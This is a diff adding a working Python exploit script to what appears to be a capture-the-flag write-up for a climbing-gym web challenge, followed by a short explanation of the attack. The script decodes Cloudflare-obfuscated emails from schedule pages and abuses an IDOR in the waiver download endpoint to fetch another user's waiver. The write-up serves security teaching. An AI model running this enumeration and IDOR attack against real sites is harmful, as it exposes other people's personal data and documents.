@@ -66,6 +66,56 @@ The server returns her waiver, which contains the flag.
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Topout" (Hack The Holiday's 2026, MEDIUM, 100 pts)
+---------------------------------------------------------------------------
+Salle d'escalade. Le telechargement de la decharge (waiver) se fait via
+  GET /waiver/download?m=<base64(email)>
+sans verifier que l'email est le NOTRE : c'est une IDOR. Les pages de planning
+/schedule/101..105 listent les participants avec leurs emails obfusques par
+Cloudflare (data-cfemail). En decodant, on trouve l'email de la fondatrice ;
+on l'encode en base64 et on telecharge SA decharge -> le flag.
+
+Usage : python exploit.py https://<instance>...
+"""
+import sys, re, base64, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+S = requests.Session()
+
+def cf_decode(h):
+    """Decode un data-cfemail Cloudflare : 1er octet = cle XOR, puis paires hex."""
+    key = int(h[:2], 16)
+    return "".join(chr(int(h[i:i+2], 16) ^ key) for i in range(2, len(h), 2))
+
+def main():
+    emails = set()
+    for cls in range(101, 106):
+        html = S.get(f"{BASE}/schedule/{cls}", timeout=20).text
+        for h in re.findall(r'data-cfemail="([0-9a-f]+)"', html):
+            emails.add(cf_decode(h))
+    print("[*] emails decodes :", sorted(emails))
+
+    # cible : fondatrice / staff (domaine @topout.gym)
+    targets = [e for e in emails if "topout" in e] or list(emails)
+    for email in targets:
+        m = base64.b64encode(email.encode()).decode()
+        r = S.get(f"{BASE}/waiver/download", params={"m": m}, timeout=20)
+        f = re.search(r"WEBVERSE\{[^}]+\}", r.text)
+        print(f"[*] waiver {email:<22} (m={m}) -> {'FLAG!' if f else r.status_code}")
+        if f:
+            print("\n[+] FLAG :", f.group(0)); return
+    print("[-] flag non trouve")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analysis
 
 **The attack path, end to end.** The waiver download is parameterized by `?m=<base64(email)>` with no check that the email belongs to the logged-in user: that is the IDOR. To find a target, we read the schedule pages that list participants with Cloudflare-obfuscated emails (`data-cfemail`); that obfuscation decodes with a simple XOR and reveals the founder's email (`margo@topout.gym`). We base64-encode that email, pass it in `m`, and the server serves us the founder's waiver, which holds the flag.
